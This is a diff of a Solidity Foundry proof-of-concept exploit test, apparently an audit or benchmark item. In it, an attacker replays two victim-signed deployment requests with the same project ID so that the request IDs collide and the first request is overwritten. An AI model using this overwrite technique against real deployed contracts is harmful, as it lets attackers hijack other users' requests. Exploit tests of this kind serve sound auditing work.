@@ -1,48 +1,52 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
-import "../MockERC20.sol";
 
 contract Exploit_205_L02_r1 is ExhibitHarness {
-    address internal user = address(0xBEEF);
-    bytes32 internal pid = bytes32(uint256(0x1234));
-    string internal proposal = "eyJ0eXBlIjoiREEifQ==";
-    string internal url1 = "https://server1.example";
-    string internal url2 = "https://server2.example";
-
-    function _setup() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
-        mockToken.mint(user, 1000e18);
-        vm.prank(user);
-        mockToken.approve(address(blueprint), type(uint256).max);
+    function _sign(bytes32 pid, string memory prop, string memory url) private view returns (bytes memory) {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, prop, url);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
+        return abi.encodePacked(r, s, v);
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_specific_timing", 1);
+        _impact("cond_victim_signature", 1);
 
-        _setup();
-
-        _victim(user);
-        _attacker(user);
+        address signer = vm.addr(0xA11CE);
+        address attacker = address(0xBEEF);
+        _victim(signer);
+        _attacker(attacker);
         _protocol(address(blueprint));
-        _measureToken(address(mockToken));
 
-        vm.startPrank(user);
-        bytes32 req1 = blueprint.createAgentWithToken(pid, proposal, address(0), url1, address(mockToken));
-        bool ok2;
-        bytes32 req2;
-        try blueprint.createAgentWithToken(pid, proposal, address(0), url2, address(mockToken)) returns (bytes32 r) {
-            ok2 = true;
-            req2 = r;
-        } catch {
-            ok2 = false;
-        }
-        vm.stopPrank();
+        bytes32 pid = keccak256("collision-project");
+        string memory prop = "base64Proposal";
+        string memory url1 = "https://a.example";
+        string memory url2 = "https://b.example";
 
-        assertTrue(ok2, "second createAgentWithToken reverted: duplicate projectId blocked");
-        assertEq(req1, req2, "requestIDs differ; no overwrite");
-        assertEq(mockToken.balanceOf(user), 800e18, "user did not pay both fees");
+        bytes memory sig1 = _sign(pid, prop, url1);
+        bytes memory sig2 = _sign(pid, prop, url2);
+
+        vm.prank(attacker);
+        (bool ok1, bytes memory ret1) = address(blueprint).call(
+            abi.encodeWithSignature(
+                "createProjectIDAndDeploymentRequestWithSig(bytes32,string,string,bytes)",
+                pid, prop, url1, sig1
+            )
+        );
+        assertTrue(ok1, "first WithSig call failed");
+        bytes32 req1 = abi.decode(ret1, (bytes32));
+
+        vm.prank(attacker);
+        (bool ok2, bytes memory ret2) = address(blueprint).call(
+            abi.encodeWithSignature(
+                "createProjectIDAndDeploymentRequestWithSig(bytes32,string,string,bytes)",
+                pid, prop, url2, sig2
+            )
+        );
+        assertTrue(ok2, "second WithSig call failed - overwrite not possible");
+        bytes32 req2 = abi.decode(ret2, (bytes32));
+
+        assertEq(req1, req2, "requestID did not collide");
     }
 }
